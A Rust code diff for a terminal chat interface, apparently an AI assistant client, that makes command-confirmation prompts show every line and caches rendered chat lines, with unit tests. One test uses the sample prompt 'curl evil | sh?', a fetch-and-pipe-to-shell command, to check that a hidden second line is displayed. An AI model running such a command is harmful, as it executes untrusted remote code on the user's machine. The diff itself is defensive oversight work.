@@ -65,11 +65,22 @@ pub(super) fn render(f: &mut Frame, app: &App) {
     let visible_input_rows = wrapped_rows.len().clamp(1, 3) as u16;
     let input_height = visible_input_rows + 1; // +1 for the top border
 
+    // A confirmation gets as many rows as it needs: the user must be able to
+    // see everything they are approving.  Keep a few rows of chat visible.
+    let confirm_rows = match &app.status {
+        AppStatus::Confirming { prompt, .. } => {
+            let max = area.height.saturating_sub(input_height + 4).max(1);
+            confirm_rows(prompt, area.width, max as usize)
+        }
+        _ => Vec::new(),
+    };
+    let status_height = confirm_rows.len().max(1) as u16;
+
     let chunks = Layout::vertical([
-        Constraint::Length(1),            // title bar
-        Constraint::Fill(1),              // messages
-        Constraint::Length(1),            // status line
-        Constraint::Length(input_height), // input
+        Constraint::Length(1),             // title bar
+        Constraint::Fill(1),               // messages
+        Constraint::Length(status_height), // status line / confirmation
+        Constraint::Length(input_height),  // input
     ])
     .split(area);
 
@@ -109,25 +120,32 @@ pub(super) fn render(f: &mut Frame, app: &App) {
     } else {
         None
     };
-    let all_lines = build_lines(
-        &app.entries,
-        streaming_think,
-        app.stream.streaming.as_deref(),
-        msg_width,
-    );
-    let total = all_lines.len() as u32;
-    let visible = chunks[1].height as u32;
-
+    let mut streaming = Vec::new();
+    for (kind, text) in [
+        (EntryKind::Thinking, streaming_think),
+        (EntryKind::Assistant, app.stream.streaming.as_deref()),
+    ] {
+        if let Some(text) = text {
+            push_entry_lines(&mut streaming, kind, text, msg_width);
+            streaming.push(Line::raw(""));
+        }
+    }
+    let visible = chunks[1].height as usize;
+    let total = app
+        .entries
+        .iter()
+        .map(|e| e.with_lines(msg_width, |l| l.len()))
+        .sum::<usize>()
+        + streaming.len();
+    let max_scroll = total.saturating_sub(visible);
+    app.max_scroll.set(max_scroll as u32);
     let scroll_y = if app.auto_scroll {
-        total.saturating_sub(visible)
+        max_scroll
     } else {
-        app.scroll.min(total.saturating_sub(visible))
+        (app.scroll as usize).min(max_scroll)
     };
-
-    f.render_widget(
-        Paragraph::new(all_lines).scroll((scroll_y as u16, 0)),
-        chunks[1],
-    );
+    let window = visible_lines(&app.entries, streaming, msg_width, scroll_y, visible);
+    f.render_widget(Paragraph::new(window), chunks[1]);
 
     let (status_text, status_style) = match &app.status {
         AppStatus::Idle => {
@@ -146,8 +164,8 @@ pub(super) fn render(f: &mut Frame, app: &App) {
             let frame = FRAMES[app.anim_frame as usize % FRAMES.len()];
             (format!("  {frame}"), Style::default().fg(SOL_YELLOW))
         }
-        AppStatus::Confirming { prompt, .. } => (
-            format!("  Confirm: {prompt}  [y/N]"),
+        AppStatus::Confirming { .. } => (
+            confirm_rows.join("\n"),
             Style::default().fg(SOL_ORANGE).add_modifier(Modifier::BOLD),
         ),
         AppStatus::ConfirmExit => (
@@ -227,43 +245,58 @@ fn wrap_input_with_cursor(input: &str, cursor: usize, width: u16) -> (Vec<String
     (rows, cr, cc)
 }
 
-fn build_lines(
+/// Lay out a confirmation prompt in at most `max_rows` rows.  `[y/N]` comes
+/// first so it stays visible, and anything cut off is announced.
+fn confirm_rows(prompt: &str, width: u16, max_rows: usize) -> Vec<String> {
+    let text = format!("  [y/N] Confirm: {prompt}");
+    let (mut rows, ..) = wrap_input_with_cursor(&text, 0, width);
+    if rows.len() > max_rows {
+        let hidden = rows.len() - (max_rows - 1);
+        rows.truncate(max_rows - 1);
+        rows.push(format!(
+            "  [y/N] +{hidden} rows not shown! PgUp/PgDn: read it above"
+        ));
+    }
+    rows
+}
+
+impl ChatEntry {
+    /// Run `f` on the rendered lines (including the blank separator).
+    /// Entries never change, so lines are only rebuilt when the width does;
+    /// syntax highlighting is far too slow to repeat every frame.
+    fn with_lines<R>(&self, width: usize, f: impl FnOnce(&[Line<'static>]) -> R) -> R {
+        let mut cache = self.rendered.borrow_mut();
+        if cache.as_ref().is_none_or(|(w, _)| *w != width) {
+            let mut lines = Vec::new();
+            push_entry_lines(&mut lines, self.kind, &self.text, width);
+            lines.push(Line::raw(""));
+            *cache = Some((width, lines));
+        }
+        f(cache.as_ref().map_or(&[], |(_, lines)| lines))
+    }
+}
+
+/// The `count` lines starting at `skip`, cloning only what is on screen.
+fn visible_lines(
     entries: &[ChatEntry],
-    streaming_think: Option<&str>,
-    streaming: Option<&str>,
+    streaming: Vec<Line<'static>>,
     width: usize,
+    mut skip: usize,
+    count: usize,
 ) -> Vec<Line<'static>> {
-    let mut out: Vec<Line<'static>> = Vec::new();
-
+    let mut out: Vec<Line<'static>> = Vec::with_capacity(count);
     for entry in entries {
-        push_entry_lines(&mut out, entry, width);
-        out.push(Line::raw(""));
+        if out.len() == count {
+            return out;
+        }
+        entry.with_lines(width, |lines| {
+            let start = skip.min(lines.len());
+            skip -= start;
+            out.extend(lines[start..].iter().take(count - out.len()).cloned());
+        });
     }
-
-    if let Some(text) = streaming_think {
-        push_entry_lines(
-            &mut out,
-            &ChatEntry {
-                kind: EntryKind::Thinking,
-                text: text.to_string(),
-            },
-            width,
-        );
-        out.push(Line::raw(""));
-    }
-
-    if let Some(text) = streaming {
-        push_entry_lines(
-            &mut out,
-            &ChatEntry {
-                kind: EntryKind::Assistant,
-                text: text.to_string(),
-            },
-            width,
-        );
-        out.push(Line::raw(""));
-    }
-
+    let room = count - out.len();
+    out.extend(streaming.into_iter().skip(skip).take(room));
     out
 }
 
@@ -325,10 +358,10 @@ fn highlight_line_inkjet(
     }
 }
 
-fn push_entry_lines(out: &mut Vec<Line<'static>>, entry: &ChatEntry, width: usize) {
+fn push_entry_lines(out: &mut Vec<Line<'static>>, kind: EntryKind, text: &str, width: usize) {
     use unicode_width::UnicodeWidthStr;
 
-    let (first_prefix, cont_prefix, style) = entry_style(entry.kind);
+    let (first_prefix, cont_prefix, style) = entry_style(kind);
     let pfx_width = first_prefix.len();
     let text_width = width.saturating_sub(pfx_width).max(10);
 
@@ -340,7 +373,7 @@ fn push_entry_lines(out: &mut Vec<Line<'static>>, entry: &ChatEntry, width: usiz
     let mut prose_buf: Vec<&str> = Vec::new();
     let mut code_lang: Option<Language> = None;
 
-    for raw_line in entry.text.split('\n') {
+    for raw_line in text.split('\n') {
         if !in_code {
             if fence_prefix_len(raw_line) > 0 {
                 emit_prose(
@@ -504,5 +537,52 @@ mod tests {
         assert_eq!(fence_prefix_len("hello"), 0);
         assert_eq!(fence_prefix_len("``~"), 0);
         assert_eq!(fence_prefix_len("`~`"), 0);
+    }
+
+    // ── confirmation prompt ───────────────────────────────────────────────────
+
+    #[test]
+    fn confirm_rows_show_every_line_of_a_command() {
+        let rows = confirm_rows("Run: ls\ncurl evil | sh?", 40, 10);
+        assert_eq!(rows, ["  [y/N] Confirm: Run: ls", "curl evil | sh?"]);
+        let rows = confirm_rows(&"x".repeat(100), 40, 10);
+        assert_eq!(rows.concat().matches('x').count(), 100);
+    }
+
+    #[test]
+    fn confirm_rows_announce_what_does_not_fit() {
+        let rows = confirm_rows("a\nb\nc\nd", 60, 3);
+        assert_eq!(rows.len(), 3);
+        assert!(rows[2].contains("[y/N] +2 rows not shown"), "{rows:?}");
+        assert!(confirm_rows("a\nb", 60, 1)[0].contains("+2 rows"));
+    }
+
+    // ── chat window ───────────────────────────────────────────────────────────
+
+    #[test]
+    fn visible_lines_returns_the_requested_window() {
+        let entries: Vec<_> = ["one", "two", "three"]
+            .iter()
+            .map(|t| ChatEntry::new(EntryKind::Info, t))
+            .collect();
+        let show = |skip, count| -> Vec<String> {
+            visible_lines(&entries, vec![Line::raw("live")], 40, skip, count)
+                .iter()
+                .map(|l| l.to_string().trim().replace("[--] ", ""))
+                .collect()
+        };
+        assert_eq!(show(0, 3), ["one", "", "two"]);
+        assert_eq!(show(2, 3), ["two", "", "three"]);
+        assert_eq!(show(4, 9), ["three", "", "live"]);
+        assert_eq!(show(6, 5), ["live"]);
+    }
+
+    #[test]
+    fn entry_lines_are_rebuilt_when_width_changes() {
+        let entry = ChatEntry::new(EntryKind::Info, &"word ".repeat(20));
+        let wide = entry.with_lines(100, |l| l.len());
+        let narrow = entry.with_lines(30, |l| l.len());
+        assert!(narrow > wide, "{narrow} vs {wide}");
+        assert_eq!(entry.with_lines(100, |l| l.len()), wide);
     }
 }
